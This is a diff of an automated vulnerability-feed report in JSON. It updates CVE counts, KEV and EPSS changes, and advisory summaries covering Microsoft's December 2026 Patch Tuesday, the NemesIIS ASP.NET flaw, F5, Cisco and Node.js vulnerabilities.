@@ -1,132 +1,176 @@
 {
-  "generated": "2026-12-09T02:59:01.885652+00:00",
-  "total": 26,
-  "kev": 2,
-  "zero_day": 10,
+  "generated": "2026-12-09T19:33:12.720589+00:00",
+  "total": 22,
+  "kev": 9,
+  "zero_day": 4,
   "enriched": 0,
-  "high_epss": 0,
-  "my_stack": 8,
-  "run_id": "48217203334",
+  "high_epss": 3,
+  "my_stack": 6,
+  "run_id": "48387059620",
   "changes": [
     {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2024-49040",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-102644",
-      "title": "Portainer: Authorization Bypass in Docker Dashboard Endpoint",
-      "link": "https://github.com/advisories/GHSA-xgxf-49p8-rqqp",
-      "stack_match": [
-        "docker"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-104193",
-      "title": "Terragrunt: CAS Git source `ref` values can execute local commands through `git fetch`",
-      "link": "https://github.com/advisories/GHSA-mgh6-c957-m897",
-      "stack_match": [
-        "terraform"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-130134",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-130196",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-135312",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-135353",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-136562",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-139934",
-      "title": "Microsoft Patch Tuesday: December 2026, (Tue, Dec 8th)",
-      "link": "https://isc.sans.edu/diary/rss/33588",
-      "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
+      "kind": "entered_kev",
       "cve": "CVE-2026-142748",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_ransomware": false
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-125812",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.21548,
+      "new_epss": 0.50443
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2017-7269",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
       "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
+        "windows"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-20961",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
+      "cve": "CVE-2017-8759",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
       "stack_match": [
-        "windows",
-        "exchange server",
-        "microsoft exchange"
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2020-0646",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2020-1147",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2023-38180",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2024-29059",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2024-35233",
+      "title": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
+      "link": "https://github.com/advisories/GHSA-hw87-7mx2-47cw",
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-77419",
+      "title": "django-email-learning: IDOR in CourseView allows any authenticated org member to view another organization's course",
+      "link": "https://github.com/advisories/GHSA-6w35-hmhh-pv63",
+      "stack_match": [
+        "python"
       ]
     }
   ],
   "findings": [
+    {
+      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20Node.js%20and%20Brotli%20Affecting%20Cisco%20Products:%20October%202026%26vs_k=1",
+      "title": "Vulnerabilities in Node.js and Brotli Affecting Cisco Products: October 2026",
+      "summary": "On October 21, 2026, Node.js announced the availability of fixes for multiple vulnerabilities across the following supported release lines: 22.x, 24.x, and 26.x. These vulnerabilities impact critical operations such as the Brotli decoder, DNS resolution, and TLS certificate validation. The vulnerabilities pose risks for remote code execution and traffic interception. For more information, see Node.js Security Release . The following vulnerabilities have a Security Impact Rating (SIR) of High and are addressed in this advisory: CVE-2026-111497 - Brotli decoder out-of-bounds write; potential remote code execution CVE-2026-105482 - DNS resolution truncation involving embedded NUL characters CVE-2026-105483 - TLS hostname validation bypass using fullwidth IP digits CVE-2026-106069 - TLS hostname validation bypass with noncanonical IP addresses For information about Splunk products and offerings, including AppDynamics, see Vulnerabilities in Node.js (CVE-2026-111497, CVE-2026-105482, CVE-2026-105483, CVE-2026-106069) on Splunk Products - October 2026 This investigation was expanded to cover Brotli outside of Node.js on October 30, 2026. The Brotli decoder flaw (CVE-2026-111497), which is in the Google Brotli C decoder, is often bundled with or linked to other software, so products beyond Node.js may be affected. For software that may be affected, see Broccoli2Shell . Important: If a product is not listed within this advisory, Cisco's review indicates that the product is not affected by these vulnerabilities. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u Security Impact Rating: High CVE: CVE-2026-105482,CVE-2026-105483,CVE-2026-106069,CVE-2026-111497",
+      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20Node.js%20and%20Brotli%20Affecting%20Cisco%20Products:%20October%202026%26vs_k=1",
+      "published": "2026-12-09T18:24:24+00:00",
+      "source": "Cisco Security Advisories (PSIRT)",
+      "tags": [
+        "network",
+        "cisco",
+        "psirt",
+        "advisory"
+      ],
+      "cve_ids": [
+        "CVE-2026-111497",
+        "CVE-2026-105482",
+        "CVE-2026-105483",
+        "CVE-2026-106069"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2026-10-27",
+      "kev_due_date": "2026-11-10",
+      "kev_vendor": "Google",
+      "kev_product": "Brotli",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.99998,
+      "epss_percentile": 0.9999,
+      "stack_match": [
+        "node.js"
+      ]
+    },
+    {
+      "id": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
+      "summary": "NemesIIS is an unauthenticated remote code execution vulnerability that Searchlight Cyber says an attacker can trigger with one HTTP request against default installations of IIS with ASP.NET Framework. Proofs-of-concept are public, and researchers report exploitation attempts in the wild. Key Takeaways CVE-2026-142748, dubbed NemesIIS, is a critical unauthenticated remote code execution vulnerability in ASP.NET on Microsoft.NET Framework, reachable through IIS. Proofs-of-concept are public, and watchTowr and Searchlight Cyber report exploitation attempts in the wild, though Microsoft and CISA do not list it as exploited. Microsoft patched it on December 8 as part of its December 2026 Patch Tuesday release. Background Tenable's Research Special Operations (RSO) team has compiled this blog to answer Frequently Asked Questions (FAQ) regarding NemesIIS, a remote code execution vulnerability in Microsoft IIS and ASP.NET Framework. FAQ What is NemesIIS? NemesIIS is the name Searchlight Cyber gave to CVE-2026-142748, a code injection vulnerability in ASP.NET on Microsoft.NET Framework. According to Microsoft, it affects ASP.NET applications on .NET Framework that allow runtime compilation, and third-party applications and frameworks that use the runtime compilation pipeline could also be affected. Searchlight Cyber says an unauthenticated, remote attacker can exploit it with one crafted HTTP request against a fresh Windows installation with IIS and ASP.NET enabled. CVE Description CVSSv3 CVE-2026-142748 .NET Framework Remote Code Execution Vulnerability 9.8 When was it disclosed? Searchlight Cyber and OpenAI jointly reported the vulnerability to Microsoft on December 2. Microsoft patched it on December 8 as part of its December 2026 Patch Tuesday release , and Searchlight Cyber announced NemesIIS the same day while holding back technical details to give defenders time to apply mitigations. Searchlight Cyber later published its full technical writeup after a proof-of-concep",
+      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
+      "published": "2026-12-09T12:04:16+00:00",
+      "source": "Tenable Security Research",
+      "tags": [
+        "cloud",
+        "research",
+        "vuln"
+      ],
+      "cve_ids": [
+        "CVE-2026-142748",
+        "CVE-2026-145693",
+        "CVE-2024-29059",
+        "CVE-2023-38180",
+        "CVE-2020-1147",
+        "CVE-2020-0646",
+        "CVE-2017-8759",
+        "CVE-2017-7269"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2021-11-03",
+      "kev_due_date": "2022-05-03",
+      "kev_vendor": "Microsoft",
+      "kev_product": ".NET Framework, SharePoint, Visual Studio",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.99823,
+      "epss_percentile": 0.99959,
+      "stack_match": [
+        "windows"
+      ]
+    },
     {
       "id": "https://isc.sans.edu/diary/rss/33588",
       "title": "Microsoft Patch Tuesday: December 2026, (Tue, Dec 8th)",
@@ -152,33 +196,26 @@
       "is_zero_day": true,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.04036,
-      "epss_percentile": 0.90948,
+      "epss": 0.09728,
+      "epss_percentile": 0.95693,
       "stack_match": []
     },
     {
-      "id": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "title": "Microsoft\u2019s December 2026 Patch Tuesday addresses 1323 CVEs (CVE-2026-145693)",
-      "summary": "102 Critical 1221 Important 0 Moderate 0 Low Microsoft addresses 1323 CVEs in the final Patch Tuesday of 2026, with four zero-days, including two that were exploited in the wild. Microsoft patched 1323 CVEs in its December 2026 Patch Tuesday release, with 102 rated critical and 1221 rated as important. Our counts omitted 2 CVEs that were already addressed by Microsoft via servicing and do not require additional customer action to resolve. This month's update includes patches for 293 products and components. The following table lists the products with the most CVEs patched this month. A full list of patched products is available in the appendix. Rank Product CVE Count 1 Microsoft Office Excel 115 2 SQL Server 103 3 Microsoft Office Word 54 4 Windows Hyper-V 52 5 Visual Studio 43 6 Microsoft Office SharePoint 42 7 Windows Kernel 34 8 Windows DNS 22 9 Microsoft Graphics Component 19 10 (Tie) Windows Management Instrumentation 17 10 (Tie) Windows NFC Class Extension 17 Elevation of Privilege (EoP) vulnerabilities accounted for 42.6% of the vulnerabilities patched this month, followed by remote code execution (RCE) vulnerabilities at 29.5%. Critical CVE-2026-145693 | Microsoft Exchange Server spoofing vulnerability CVE-2026-145693 is a spoofing vulnerability affecting Microsoft Exchange Server. It received a CVSSv3 score of 9.3 and was rated as critical. According to Microsoft, this vulnerability was exploited in the wild, making it one of two zero-days addressed this month. An unauthenticated attacker could exploit an improper neutralization of input during web page generation in Microsoft Exchange Server to perform spoofing over a network. Successful exploitation would allow an attacker to perform spoofing attacks. This marks the seventh consecutive month with Microsoft Exchange Server patches. Historically, Microsoft Exchange Server has received 58 total CVEs since January 2022. Prior zero-days in this family include CVE-2024-49040 in November 2024. Critical CVE-2026-",
-      "link": "https://www.tenable.com/blog/microsofts-december-2026-patch-tuesday-addresses-1323-cves-cve-2026-145693",
-      "published": "2026-12-08T19:03:40+00:00",
-      "source": "Tenable Security Research",
+      "id": "https://www.rapid7.com/blog/post/em-patch-tuesday-december-2026",
+      "title": "Patch Tuesday - December 2026",
+      "summary": "Microsoft is publishing 1,329 own-product vulnerabilities on December 2026 Patch Tuesday, including 811 vulnerabilities in Windows. December has historically been a quieter month where Microsoft often avoided publishing large swathes of updates, but as 2026 draws to a close, that now seems like a quaint tradition from the distant past. Nothing published today is known to be exploited, although Microsoft has published two exploited vulnerabilities out of band since last Patch Tuesday. Microsoft is aware of public disclosure for two other vulnerabilities published today. Exchange OWA: zero-day spoofing By its very nature, Microsoft Exchange must expect to receive input from anyone anywhere on the internet. It\u2019s a tough job at the best of times, and these are perhaps not the best of times. Microsoft typically publishes vulnerabilities for most products on a predictable cadence: the second Tuesday of every month. Sometimes, however, Microsoft publishes an out-of-cycle vulnerability. Exchange admins should be aware of CVE-2026-145693 , a spoofing vulnerability published on December 6, 2026, and marked as already exploited in the wild at that time. An attacker sends a specially crafted email to the Exchange Server, hoping that a user will then view the email using Outlook on the web (commonly also known as OWA). Once the malicious email is viewed, the attacker achieves script execution in the context of the user. The immediate bad news: there\u2019s still no patch, although the relevant Microsoft blog does commit to releasing a security update for Exchange Server Subscription Edition in the future, although without an ETA for the subscription element to deliver on the premise. We can speculate that this is a quirk of timing and that Microsoft simply didn\u2019t have enough time to get a patch in place for today\u2019s Patch Tuesday. Exchange admins wondering what to do about CVE-2026-145693 in the meantime are directed towards a set of emergency mitigation measures , which are incomplet",
+      "link": "https://www.rapid7.com/blog/post/em-patch-tuesday-december-2026",
+      "published": "2026-12-08T21:50:16+00:00",
+      "source": "Rapid7 Blog",
       "tags": [
-        "cloud",
         "research",
-        "vuln"
+        "metasploit"
       ],
       "cve_ids": [
         "CVE-2026-145693",
-        "CVE-2024-49040",
-        "CVE-2026-139934",
         "CVE-2026-20961",
-        "CVE-2026-135312",
-        "CVE-2026-130196",
-        "CVE-2026-135353",
-        "CVE-2026-142748",
-        "CVE-2026-136562",
-        "CVE-2026-130134"
+        "CVE-2026-139934",
+        "CVE-2026-135312"
       ],
       "in_kev": true,
       "kev_date_added": "2026-12-04",
@@ -189,45 +226,164 @@
       "is_zero_day": true,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.08467,
-      "epss_percentile": 0.95178,
+      "epss": 0.09728,
+      "epss_percentile": 0.95693,
       "stack_match": [
         "windows",
+        "outlook",
         "exchange server",
         "microsoft exchange"
       ]
     },
     {
-      "id": "https://www.bleepingcomputer.com/news/microsoft/microsoft-december-2026-patch-tuesday-fixes-1-541-flaws-four-zero-days/",
-      "title": "Microsoft December 2026 Patch Tuesday fixes 1,541 flaws, four zero days",
-      "summary": "Today is Microsoft's December 2026 Patch Tuesday, with security updates addressing a record-breaking 1,541 vulnerabilities, including two publicly disclosed flaws and two zero-days exploited in attacks. [...]",
-      "link": "https://www.bleepingcomputer.com/news/microsoft/microsoft-december-2026-patch-tuesday-fixes-1-541-flaws-four-zero-days/",
-      "published": "2026-12-08T19:03:53+00:00",
-      "source": "Bleeping Computer",
+      "id": "CVE-2026-145717",
+      "title": "CVE-2026-145717 \u2014 F5 BIG-IP APM Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection') Vulnerability",
+      "summary": "Vendor: F5 | Product: BIG-IP APM. F5 BIG-IP Access Policy Manager (APM) contains an improper neutralization of directives in dynamically evaluated code vulnerability when APM is provisioned and a Virtual Desktop Infrastructure (VDI) profile is configured. An unauthenticated remote attacker can send crafted requests that cause the Traffic Management Microkernel (TMM) to execute attacker-supplied code. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA\u2019s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA\u2019s \u201cForensics Triage Requirements\u201d (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. (due 2026-12-12)",
+      "link": "https://nvd.nist.gov/vuln/detail/CVE-2026-145717",
+      "published": "2026-12-09",
+      "source": "CISA KEV",
       "tags": [
-        "news",
-        "malware"
+        "cisa",
+        "kev",
+        "actively-exploited"
       ],
-      "cve_ids": [],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
+      "cve_ids": [
+        "CVE-2026-145717"
+      ],
+      "is_kev": true,
+      "in_kev": true,
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_vendor": "F5",
+      "kev_product": "BIG-IP APM",
       "kev_ransomware": false,
       "is_zero_day": true,
-      "is_high_severity": true,
+      "is_high_severity": false,
+      "is_priority_product": true,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "https://isc.sans.edu/diary/rss/33594",
+      "title": "Threat Hunting With Cloudflare's GraphQL Analytics API, (Wed, Dec 9th)",
+      "summary": "How can you know if you are being targeted with attacks like NemesIIS if you have a CloudFlare Web Application Firewall (WAF)? Everything in this diary assumes one thing about your setup. Your site sits behind a WAF, and the origin server only accepts requests that come through it. By origin, I mean the server that actually hosts the site. Anything that tries to reach the origin on its own IP address, on another port or by any other route around the WAF gets no answer. If that is not the case yet, the GraphQL datasets will be missing whatever an attacker chooses to send directly. The techniques below lose most of their value in that situation, so it is worth closing that gap first. The What to Do section near the end explains how to close it and how to check it from the outside.",
+      "link": "https://isc.sans.edu/diary/rss/33594",
+      "published": "2026-12-09T18:12:08+00:00",
+      "source": "SANS Internet Storm Center",
+      "tags": [
+        "sans",
+        "isc"
+      ],
+      "cve_ids": [
+        "CVE-2025-55182"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2025-12-05",
+      "kev_due_date": "2025-12-12",
+      "kev_vendor": "Meta",
+      "kev_product": "React Server Components",
+      "kev_ransomware": true,
+      "is_zero_day": true,
+      "is_high_severity": false,
+      "is_priority_product": false,
+      "epss": 0.99731,
+      "epss_percentile": 0.99952,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-142748",
+      "title": "CVE-2026-142748 \u2014 Microsoft .NET Framework Code Injection Vulnerability",
+      "summary": "Vendor: Microsoft | Product: .NET Framework. Microsoft .NET Framework contains a code injection vulnerability in the ASP.NET dynamic compilation pipeline that allows an unauthenticated attacker to execute arbitrary code via a specially crafted HTTP request path processed by an affected application. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA\u2019s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA\u2019s \u201cForensics Triage Requirements\u201d (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. (due 2026-12-12)",
+      "link": "https://nvd.nist.gov/vuln/detail/CVE-2026-142748",
+      "published": "2026-12-09",
+      "source": "CISA KEV",
+      "tags": [
+        "cisa",
+        "kev",
+        "actively-exploited"
+      ],
+      "cve_ids": [
+        "CVE-2026-142748"
+      ],
+      "is_kev": true,
+      "in_kev": true,
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_vendor": "Microsoft",
+      "kev_product": ".NET Framework",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": false,
+      "is_priority_product": false,
+      "epss": 0.09176,
+      "epss_percentile": 0.95507,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-144435",
+      "title": "CVE-2026-144435 \u2014 F5 AI Guardrails and Red Team Server-Side Request Forgery Vulnerability",
+      "summary": "Vendor: F5 | Product: AI Guardrails and Red Team. F5 AI Guardrails and F5 AI Red Team contains a server-side request forgery vulnerability. When configured with the non-default CAI_MODERATOR_ALLOW_WORKFLOW_PRIVATE_URL setting enabled, an authenticated attacker with high-level administrative access may cause the affected system to send HTTP requests to services on the local network. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA\u2019s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA\u2019s \u201cForensics Triage Requirements\u201d (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. (due 2026-12-23)",
+      "link": "https://nvd.nist.gov/vuln/detail/CVE-2026-144435",
+      "published": "2026-12-09",
+      "source": "CISA KEV",
+      "tags": [
+        "cisa",
+        "kev",
+        "actively-exploited"
+      ],
+      "cve_ids": [
+        "CVE-2026-144435"
+      ],
+      "is_kev": true,
+      "in_kev": true,
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-23",
+      "kev_vendor": "F5",
+      "kev_product": "AI Guardrails and Red Team",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": false,
       "is_priority_product": false,
       "epss": null,
       "epss_percentile": null,
       "stack_match": []
     },
     {
-      "id": "https://www.securityweek.com/microsofts-december-patches-fix-1300-flaws-but-not-the-exchange-zero-day/",
-      "title": "Microsoft\u2019s December Patches Fix 1,300 Flaws but Not the Exchange Zero-Day",
-      "summary": "Two of the vulnerabilities fixed with the latest Patch Tuesday updates have been publicly disclosed. The post Microsoft\u2019s December Patches Fix 1,300 Flaws but Not the Exchange Zero-Day appeared first on SecurityWeek .",
-      "link": "https://www.securityweek.com/microsofts-december-patches-fix-1300-flaws-but-not-the-exchange-zero-day/",
-      "published": "2026-12-08T18:58:50+00:00",
+      "id": "CVE-2026-131530",
+      "title": "CVE-2026-131530 \u2014 Cisco Secure Email Gateway Improper Neutralization of Directives in Dynamically Evaluated Code Vulnerability",
+      "summary": "Vendor: Cisco | Product: Secure Email Gateway. Cisco AsyncOS Software for Cisco Secure Email Gateway contains an improper neutralization of directives in dynamically evaluated code vulnerability in the Anti-Spam engine's email-header parsing logic. An unauthenticated remote attacker can send a crafted email containing arbitrary code in certain SMTP headers, which may result in root-level command execution on the underlying operating system. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA\u2019s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA\u2019s \u201cForensics Triage Requirements\u201d (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. (due 2026-12-12)",
+      "link": "https://nvd.nist.gov/vuln/detail/CVE-2026-131530",
+      "published": "2026-12-09",
+      "source": "CISA KEV",
+      "tags": [
+        "cisa",
+        "kev",
+        "actively-exploited"
+      ],
+      "cve_ids": [
+        "CVE-2026-131530"
+      ],
+      "is_kev": true,
+      "in_kev": true,
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_vendor": "Cisco",
+      "kev_product": "Secure Email Gateway",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": false,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "https://www.securityweek.com/ics-patch-tuesday-siemens-schneider-close-out-the-year/",
+      "title": "ICS Patch Tuesday: Siemens, Schneider Close Out the Year",
+      "summary": "Siemens and Schneider Electric published over a dozen advisories on December\u2019s Patch Tuesday, with some Siemens flaws still unpatched. The post ICS Patch Tuesday: Siemens, Schneider Close Out the Year appeared first on SecurityWeek .",
+      "link": "https://www.securityweek.com/ics-patch-tuesday-siemens-schneider-close-out-the-year/",
+      "published": "2026-12-09T13:39:14+00:00",
       "source": "SecurityWeek",
       "tags": [
         "news",
@@ -248,16 +404,15 @@
       "stack_match": []
     },
     {
-      "id": "https://openai.com/index/vulnerability-response-with-ai",
-      "title": "Scaling a coordinated response to critical vulnerabilities",
-      "summary": "Learn how OpenAI uses Codex to coordinate vulnerability response, assess risks across software products, and test defenses before patches are available.",
-      "link": "https://openai.com/index/vulnerability-response-with-ai",
-      "published": "2026-12-08T18:00:00+00:00",
-      "source": "OpenAI Blog",
+      "id": "https://www.securityweek.com/chrome-firefox-updates-patch-387-vulnerabilities/",
+      "title": "Chrome, Firefox Updates Patch 387 Vulnerabilities",
+      "summary": "The browser updates resolve nearly 170 critical and high-severity flaws. None of them have been exploited in the wild. The post Chrome, Firefox Updates Patch 387 Vulnerabilities appeared first on SecurityWeek .",
+      "link": "https://www.securityweek.com/chrome-firefox-updates-patch-387-vulnerabilities/",
+      "published": "2026-12-09T11:30:21+00:00",
+      "source": "SecurityWeek",
       "tags": [
-        "ai",
-        "llm",
-        "safety"
+        "news",
+        "research"
       ],
       "cve_ids": [],
       "in_kev": false,
@@ -271,14 +426,16 @@
       "is_priority_product": false,
       "epss": null,
       "epss_percentile": null,
-      "stack_match": []
+      "stack_match": [
+        "chrome"
+      ]
     },
     {
-      "id": "https://www.bleepingcomputer.com/news/security/when-there-is-no-patch-five-layers-an-msp-needs-against-zero-day-attacks/",
-      "title": "When There Is No Patch: Five Layers an MSP Needs Against Zero-Day Attacks",
-      "summary": "Zero-day attacks leave managed service providers scrambling to protect client environments when no vendor patch is available. Acronis examines five layers of defense MSPs can implement to detect exploitation, contain attacks, limit their impact, and safely recover affected systems. [...]",
-      "link": "https://www.bleepingcomputer.com/news/security/when-there-is-no-patch-five-layers-an-msp-needs-against-zero-day-attacks/",
-      "published": "2026-12-08T15:01:11+00:00",
+      "id": "https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/",
+      "title": "Ivanti warns of max-severity ITSM remote code execution flaw",
+      "summary": "\u200bIvanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. [...]",
+      "link": "https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/",
+      "published": "2026-12-09T10:50:25+00:00",
       "source": "Bleeping Computer",
       "tags": [
         "news",
@@ -299,68 +456,15 @@
       "stack_match": []
     },
     {
-      "id": "https://blog.trailofbits.com/2026/12/08/a-patching-playbook-built-from-500-merged-fixes/",
-      "title": "A patching playbook built from 500+ merged fixes",
